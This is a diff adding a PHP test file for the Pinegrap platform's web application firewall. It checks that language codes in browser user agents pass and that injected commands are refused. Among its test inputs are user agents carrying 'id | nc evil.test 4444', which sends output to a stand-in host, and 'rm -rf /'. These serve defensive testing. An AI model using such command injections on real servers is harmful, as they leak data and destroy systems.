@@ -1,0 +1,90 @@
+<?php
+/**
+ * Pinegrap - Enterprise Website Platform
+ *
+ * Which requests the firewall's signature scan refuses, asked of a whole
+ * request (waf_scan_request(): query string, body, cookies, address, referrer
+ * and user agent together), and which scripts its sensitive allowance counts.
+ *
+ * @author      Erdal Güral (Kodpen)
+ * @link        https://kodpen.com
+ * @copyright   2017–2026 Kodpen
+ * @license     https://opensource.org/licenses/mit-license.html MIT License
+ */
+
+if (!defined('PG_TEST_RUNNER')) {
+	exit;
+}
+
+require_once(PG_FUNCTIONS_DIR . '/waf.php');
+
+// The scan's result for one request, the globals restored after it.
+function waf_rule_matching_test_scan(array $request)
+{
+	$saved = array($_GET, $_POST, $_COOKIE, $_SERVER);
+
+	$_GET = $request['get'] ?? array();
+	$_POST = $request['post'] ?? array();
+	$_COOKIE = $request['cookie'] ?? array();
+	$_SERVER['REQUEST_URI'] = $request['uri'] ?? ('/search' . ($_GET ? '?' . http_build_query($_GET) : ''));
+	$_SERVER['HTTP_REFERER'] = $request['referer'] ?? '';
+	$_SERVER['HTTP_USER_AGENT'] = $request['agent'] ?? 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)';
+
+	$result = waf_scan_request();
+
+	list($_GET, $_POST, $_COOKIE, $_SERVER) = $saved;
+
+	return $result;
+}
+
+function waf_rule_matching_test_note($label, array $result)
+{
+	$hits = array();
+
+	foreach ($result['hits'] as $hit) {
+		$hits[] = $hit['id'] . ' @ ' . $hit['target'];
+	}
+
+	return $label . ' scored ' . $result['score'] . ': ' . implode(', ', $hits);
+}
+
+// Under the Medium threshold as a query parameter and as a form field.
+function waf_rule_matching_test_passes($value)
+{
+	foreach (array('get' => 'q', 'post' => 'message') as $source => $name) {
+		$result = waf_rule_matching_test_scan(array($source => array($name => $value)));
+		pg_assert_true($result['score'] < WAF_THRESHOLD_MEDIUM, waf_rule_matching_test_note($source . ' ' . $value, $result));
+	}
+}
+
+// At or over the Medium threshold in both.
+function waf_rule_matching_test_refused($value)
+{
+	foreach (array('get' => 'q', 'post' => 'message') as $source => $name) {
+		$result = waf_rule_matching_test_scan(array($source => array($name => $value)));
+		pg_assert_true($result['score'] >= WAF_THRESHOLD_MEDIUM, waf_rule_matching_test_note($source . ' ' . $value, $result));
+	}
+}
+
+// A browser names its language in its user agent: "id" is Indonesian, "rm"
+// Romansh, not a command. A command elsewhere in the agent still counts.
+function test_waf_rule_matching_user_agent_language()
+{
+	$agents = array(
+		'Mozilla/5.0 (Linux; U; Android 9; id; CPH1923 Build/PKQ1) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/57.0 UCBrowser/12.13 Mobile Safari/537.36',
+		'Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) Instagram 300.0 (iPhone14,5; iOS 16_6; id_ID; id; scale=3.00; 1170x2532)',
+		'UCWEB/2.0 (Java; U; MIDP-2.0; id; nokia) U2/1.0',
+		'Mozilla/5.0 (X11; U; Linux i686; rm; rv:1.9) Gecko/2009',
+		'Mozilla/5.0 (Macintosh; U; PPC Mac OS X; id)',
+	);
+
+	foreach ($agents as $agent) {
+		$result = waf_rule_matching_test_scan(array('agent' => $agent));
+		pg_assert_same(0, $result['score'], waf_rule_matching_test_note($agent, $result));
+	}
+
+	foreach (array('Mozilla/5.0; id;', 'x (y; ls;)', 'Mozilla/5.0 (X11; id | nc evil.test 4444)', 'Mozilla/5.0 (X11; rm -rf /)') as $agent) {
+		$result = waf_rule_matching_test_scan(array('agent' => $agent));
+		pg_assert_true($result['score'] >= WAF_THRESHOLD_MEDIUM, waf_rule_matching_test_note($agent, $result));
+	}
+}
